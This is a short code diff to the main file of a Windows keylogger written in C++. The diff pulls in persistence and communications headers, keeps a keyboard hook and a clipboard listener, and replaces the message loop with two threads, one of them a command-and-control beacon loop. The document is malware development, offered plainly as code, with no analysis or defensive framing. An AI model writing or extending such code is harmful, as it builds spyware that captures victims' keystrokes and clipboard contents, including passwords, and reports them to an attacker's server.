@@ -1,7 +1,9 @@
 #include <windows.h>
 #include <iostream>
+#include <thread>
 #include <keylogger.h>
 #include <persistence.h>
+#include <comms.h>
 
 #pragma comment(lib, "User32.lib")
 
@@ -32,17 +34,11 @@ int main(int argc, char* argv[]) {
     HWND hwnd = kl.CreateCbWindow();
     AddClipboardFormatListener(hwnd);
     
-    MSG msg;
-    BOOL bRet;
-    while (bRet = GetMessage(&msg, NULL, 0, 0) != 0) {
-        if (bRet == -1) {
-            std::cerr << "GetMessage failed: " << GetLastError() << std::endl;
-            break;
-        } else {
-            TranslateMessage(&msg);
-            DispatchMessage(&msg);
-        }
-    }
+    std::thread getMsg(&Keylogger::GetMessageLoop);
+    std::thread C2Beacon(beaconLoop);
+
+    getMsg.join();
+    C2Beacon.join();
 
     UnhookWindowsHookEx(hKeyboardHook);
     RemoveClipboardFormatListener(hwnd);
